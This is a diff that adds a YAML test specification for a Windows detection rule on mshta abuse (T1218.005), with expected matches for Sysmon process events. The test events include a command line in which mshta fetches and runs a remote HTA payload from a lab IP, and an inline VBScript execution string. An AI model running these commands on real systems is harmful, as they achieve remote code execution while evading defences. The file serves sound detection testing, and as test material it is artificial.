@@ -1,0 +1,31 @@
+rule_id: 100504
+name: Mshta abuse
+technique: T1218.005
+tactic: Defense Evasion
+platform: windows
+split: dev
+log_source: Microsoft-Windows-Sysmon/Operational (EID 1)
+attack_script: attacks/windows/T1218.005-mshta-abuse.ps1
+rule_file: rules/defense_evasion.xml
+status: drafted
+
+test_cases:
+  - name: mshta remote URL
+    expect_match: true
+    expect_rule_id: 100504
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\mshta.exe'
+      win.eventdata.commandLine: 'mshta.exe http://192.168.56.99/payload.hta'
+  - name: mshta vbscript inline
+    expect_match: true
+    expect_rule_id: 100504
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\mshta.exe'
+      win.eventdata.commandLine: 'mshta.exe vbscript:Execute("CreateObject(""WScript.Shell"").Run(""calc.exe""):close")'
+  - name: mshta no args (benign)
+    expect_match: false
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\mshta.exe'
+      win.eventdata.commandLine: 'mshta.exe'
